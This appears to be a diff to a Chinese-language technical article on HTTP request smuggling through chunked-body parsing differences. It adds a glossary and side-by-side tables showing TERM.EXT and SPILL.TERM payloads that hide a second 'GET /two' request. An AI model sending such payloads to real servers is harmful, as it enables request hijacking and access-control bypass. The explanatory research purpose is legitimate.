@@ -657,11 +657,20 @@ Content-Xength: 50
 
 在 chunked body 中，每个 chunk 以 size 行开始：十六进制长度、`;` 之后可选的 **chunk extensions**（例如 `e;foo=bar`），以及 CRLF。chunk 行只有 `\r\n` 才是合法终止符：RFC 对请求行和头部允许的「单独 `\n`」例外不适用于 chunked body。实践中很多解析器很宽松：有的接受裸 `\n`（或 `\r`、`\rX`）作为行尾，有的在 chunk data 后跳过任意两个字节当作 `\r\n`，还有的接受超长 chunk 并忽略声明长度之后的多余字节（「spill」）[链-38](https://w4ke.info/2025/06/18/funky-chunks.html)。
 
+**记号与术语**
+
+- `A.B`＝前端代理按 A 解析、后端服务器按 B 解析（顺序为 proxy . server）。
+- `TERM`＝terminator（行终止符），合法值是 `\r\n`；宽松解析器接受 `\n`、`\r`、`\rX` 或任意两字节。
+- `EXT`＝chunk extension（chunk size 之后以 `;` 开头的扩展段）。
+- `SPILL`＝超出 chunk 声明长度的溢出字节。
+- `TRAIL`＝chunked trailer 段（`0\r\n` 之后）。
+- `overread`＝固定跳过两个字节当 CRLF，吃掉下一个 size 行 1 字节的变体。
+
 当前端与后端以不同方式宽松时，它们会对 chunk 的起止位置产生分歧。这种分歧不依赖 `Content-Length` 与 `Transfer-Encoding` 的混淆，而且 chunk extensions 可以合法转发（许多中间层会剥离或规范化它们）。该研究给出的变体命名如下 [链-38](https://w4ke.info/2025/06/18/funky-chunks.html)：
 
-- **TERM.EXT**：代理把 chunk extension 中的某个序列（例如裸 `\n`）读作行尾，而服务器把它读作扩展的一部分。
-- **EXT.TERM**：代理把该序列读作扩展的一部分，而服务器把它读作行尾。
-- **TERM.SPILL / SPILL.TERM**：一端接受超长 chunk 并忽略 spill，另一端在这些额外字节中找到了行终止符（例如把 `XX` 当作 CRLF，或 `\rX`）。
+- **TERM.EXT（terminator.extension）**：代理把 chunk extension 中的某个序列（例如裸 `\n`）读作行尾，而服务器把它读作扩展的一部分。
+- **EXT.TERM（extension.terminator）**：代理把该序列读作扩展的一部分，而服务器把它读作行尾。
+- **TERM.SPILL / SPILL.TERM（terminator.spill / spill.terminator）**：一端接受超长 chunk 并忽略 spill，另一端在这些额外字节中找到了行终止符（例如把 `XX` 当作 CRLF，或 `\rX`）。
 
 补充篇还加入了 **overreads**（一端总是固定消费两个字节作为 CRLF，而另一端接受一字节或空终止符，于是吃掉下一个 size 行的一个字节，导致 chunk 大小不同）以及 **TRAIL.TERM / TERM.TRAIL**（chunked trailer 段中的裸 `\n`）。TERM.TRAIL 还需要后端存在提前响应的 gadget [链-39](https://w4ke.info/2025/10/29/funky-chunks-2.html)。
 
@@ -685,6 +694,48 @@ Transfer-Encoding: chunked\r\n
 \r\n
 ```
 
+![TERM.EXT 双视角对照：代理按 TERM、后端按 EXT 切分](./assets/funky-chunks-term-ext.svg)
+
+<table border="1" cellspacing="0" cellpadding="6">
+<tr>
+<th align="left">前端代理视角（TERM）</th>
+<th align="left">后端服务器视角（EXT）</th>
+</tr>
+<tr>
+<td valign="top"><pre><code>GET /one HTTP/1.1\r\n
+Host: localhost\r\n
+Transfer-Encoding: chunked\r\n
+\r\n
+<span style="background-color:#ffc6bf">2;\n</span> <small style="color:#777">chunk header</small>
+<span style="background-color:#ffc6bf">xx\r\n</span> <small style="color:#777">chunk body</small>
+<span style="background-color:#bfd3ff">45\r\n</span> <small style="color:#777">chunk header</small>
+<span style="background-color:#bfd3ff">0\r\n</span> <small style="color:#777">chunk body</small>
+<span style="background-color:#bfd3ff">\r\n</span>
+<span style="background-color:#bfd3ff">GET /two HTTP/1.1\r\n</span>
+<span style="background-color:#bfd3ff">Host: localhost\r\n</span>
+<span style="background-color:#bfd3ff">Transfer-Encoding: chunked\r\n</span>
+<span style="background-color:#bfd3ff">\r\n</span>
+<span style="background-color:#ffeabf">0\r\n</span> <small style="color:#777">last chunk</small>
+<span style="background-color:#ffeabf">\r\n</span></code></pre></td>
+<td valign="top"><pre><code>GET /one HTTP/1.1\r\n
+Host: localhost\r\n
+Transfer-Encoding: chunked\r\n
+\r\n
+<span style="background-color:#ffc6bf">2;\nxx\r\n</span> <small style="color:#777">chunk header</small>
+<span style="background-color:#ffc6bf">45\r\n</span> <small style="color:#777">chunk body</small>
+<span style="background-color:#ffeabf">0\r\n</span> <small style="color:#777">last chunk</small>
+<span style="background-color:#ffeabf">\r\n</span>
+<span style="background-color:#bfd3ff">GET /two HTTP/1.1\r\n</span> <small style="color:#777">请求 #2</small>
+<span style="background-color:#bfd3ff">Host: localhost\r\n</span>
+<span style="background-color:#bfd3ff">Transfer-Encoding: chunked\r\n</span>
+<span style="background-color:#bfd3ff">\r\n</span>
+<span style="background-color:#bfd3ff">0\r\n</span>
+<span style="background-color:#bfd3ff">\r\n</span></code></pre></td>
+</tr>
+</table>
+
+图例：<span style="background-color:#ffc6bf">红</span> = chunk 1；<span style="background-color:#bfd3ff">蓝</span> = chunk 2 / 被隐藏的 `GET /two`；<span style="background-color:#ffeabf">橙</span> = last chunk。
+
 SPILL.TERM 示例：代理忽略 `AAAAA` 之后的 spill `\rX2`，把 `45` 当作下一个 chunk 大小。服务器把 `\rX` 当作行终止符，把 `2` 读作下一个 chunk 大小，并把 `45` 当作其数据 [链-38](https://w4ke.info/2025/06/18/funky-chunks.html)：
 
 ```http
@@ -696,6 +747,50 @@ AAAAA\rX2\r\n
 GET /two HTTP/1.1\r\n
 ...
 ```
+
+![SPILL.TERM 双视角对照：代理按 SPILL、后端按 TERM 切分](./assets/funky-chunks-spill-term.svg)
+
+<table border="1" cellspacing="0" cellpadding="6">
+<tr>
+<th align="left">前端代理视角（SPILL）</th>
+<th align="left">后端服务器视角（TERM）</th>
+</tr>
+<tr>
+<td valign="top"><pre><code>GET /one HTTP/1.1\r\n
+Host: localhost\r\n
+Transfer-Encoding: chunked\r\n
+\r\n
+<span style="background-color:#ffc6bf">5\r\n</span> <small style="color:#777">chunk header</small>
+<span style="background-color:#ffc6bf">AAAAA\rX2\r\n</span> <small style="color:#777">chunk body</small>
+<span style="background-color:#bfd3ff">45\r\n</span> <small style="color:#777">chunk header</small>
+<span style="background-color:#bfd3ff">0\r\n</span> <small style="color:#777">chunk body</small>
+<span style="background-color:#bfd3ff">\r\n</span>
+<span style="background-color:#bfd3ff">GET /two HTTP/1.1\r\n</span>
+<span style="background-color:#bfd3ff">Host: localhost\r\n</span>
+<span style="background-color:#bfd3ff">Transfer-Encoding: chunked\r\n</span>
+<span style="background-color:#bfd3ff">\r\n</span>
+<span style="background-color:#ffeabf">0\r\n</span> <small style="color:#777">last chunk</small>
+<span style="background-color:#ffeabf">\r\n</span></code></pre></td>
+<td valign="top"><pre><code>GET /one HTTP/1.1\r\n
+Host: localhost\r\n
+Transfer-Encoding: chunked\r\n
+\r\n
+<span style="background-color:#ffc6bf">5\r\n</span> <small style="color:#777">chunk header</small>
+<span style="background-color:#ffc6bf">AAAAA\rX</span> <small style="color:#777">chunk body</small>
+<span style="background-color:#bfd3ff">2\r\n</span> <small style="color:#777">chunk header</small>
+<span style="background-color:#bfd3ff">45\r\n</span> <small style="color:#777">chunk body</small>
+<span style="background-color:#ffeabf">0\r\n</span> <small style="color:#777">last chunk</small>
+<span style="background-color:#ffeabf">\r\n</span>
+<span style="background-color:#bfd3ff">GET /two HTTP/1.1\r\n</span> <small style="color:#777">请求 #2</small>
+<span style="background-color:#bfd3ff">Host: localhost\r\n</span>
+<span style="background-color:#bfd3ff">Transfer-Encoding: chunked\r\n</span>
+<span style="background-color:#bfd3ff">\r\n</span>
+<span style="background-color:#bfd3ff">0\r\n</span>
+<span style="background-color:#bfd3ff">\r\n</span></code></pre></td>
+</tr>
+</table>
+
+图例：<span style="background-color:#ffc6bf">红</span> = chunk 1；<span style="background-color:#bfd3ff">蓝</span> = chunk 2 / 被隐藏的 `GET /two`；<span style="background-color:#ffeabf">橙</span> = last chunk。
 
 黑盒检测使用超时探针，思路类似经典 CL.TE / TE.CL 时间技术。有漏洞的前端会在第一个 `0\r\n\r\n` 处停止并丢弃 body 的最后部分，后端则在等待缺失的数据，于是响应延迟。下面是 TERM.EXT 探针（EXT.TERM 则把 `10` / `1f` 改成 `22` / `c`）[链-38](https://w4ke.info/2025/06/18/funky-chunks.html)：
 
